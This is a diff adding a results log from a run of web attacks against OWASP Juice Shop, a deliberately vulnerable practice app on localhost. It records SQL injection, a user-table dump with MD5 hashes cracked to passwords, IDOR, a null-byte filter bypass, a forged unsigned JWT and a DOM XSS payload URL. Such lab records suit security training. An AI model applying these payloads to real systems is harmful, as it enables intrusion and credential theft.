@@ -1,0 +1,51 @@
+
+=== 1. SQLi login bypass
+200 logged in as: admin@juice-sh.op
+
+=== 2. UNION SQLi -> user table dump
+200 25 rows, e.g.: [('admin@juice-sh.op', '0192023a7bbd73250516f069df18b500'), ('jim@juice-sh.op', 'e541ca7ecf72b8d1286474fc613e5e45'), ('bender@juice-sh.op', '0c36e517e3fa95aabf1bbffc6744a4ef')]
+
+=== 3. Crack unsalted MD5 with a wordlist
+cracked: {'admin@juice-sh.op': 'admin123', 'jim@juice-sh.op': 'ncc-1701', 'ethereum@juice-sh.op': 'private'}
+normal login as admin with cracked password: 200
+
+=== 4. IDOR on /rest/basket/<id>
+basket 1: HTTP 200 ['Apple Juice (1000ml)', 'Orange Juice (1000ml)', 'Eggfruit Juice (500ml)']
+basket 2: HTTP 200 ['Raspberry Juice (1000ml)']
+basket 3: HTTP 200 ['Raspberry Juice (1000ml)']
+
+=== 5. /ftp exposure + null-byte filter bypass
+/ftp listing HTTP 200 -> ['acquisitions.md', 'announcement_encrypted.md', 'coupons_2013.md.bak', 'eastere.gg', 'encrypt.pyc', 'incident-support.kdbx', 'legal.md', 'package-lock.json.bak', 'package.json.bak', 'suspicious_errors.yml']
+confidential acquisitions.md: 200 b'# Planned Acquisitions\n\n> This document is confidential! Do not distri'
+direct .bak: 403
+with %2500.md: 200 b'{\n  "name": "juice-shop",\n  "version": "6.2.0-SNAPSHOT",\n  "'
+
+=== 6. Forged unsigned JWT
+whoami with forged token: 200 {'user': {}}
+
+=== Solved challenges (server-side)
+  [1*] Confidential Document  (Sensitive Data Exposure)
+  [1*] Error Handling  (Security Misconfiguration)
+  [4*] Forgotten Developer Backup  (Sensitive Data Exposure)
+  [2*] Login Admin  (Injection)
+  [2*] Password Strength  (Broken Authentication)
+  [5*] Unsigned JWT  (Vulnerable Components)
+  [4*] User Credentials  (Injection)
+  [2*] View Basket  (Broken Access Control)
+  [4*] Poison Null Byte  (Improper Input Validation)
+
+=== 7. DOM XSS (headless browser)
+open: http://127.0.0.1:3000/#/search?q=%3Ciframe%20src%3D%22javascript%3Aalert%28%60xss%60%29%22%3E
+ALERT fired in the browser, message = 'xss'
+
+=== Solved after all steps
+  [1*] Confidential Document  (Sensitive Data Exposure)
+  [1*] DOM XSS  (XSS)
+  [1*] Error Handling  (Security Misconfiguration)
+  [4*] Forgotten Developer Backup  (Sensitive Data Exposure)
+  [2*] Login Admin  (Injection)
+  [2*] Password Strength  (Broken Authentication)
+  [5*] Unsigned JWT  (Vulnerable Components)
+  [4*] User Credentials  (Injection)
+  [2*] View Basket  (Broken Access Control)
+  [4*] Poison Null Byte  (Improper Input Validation)
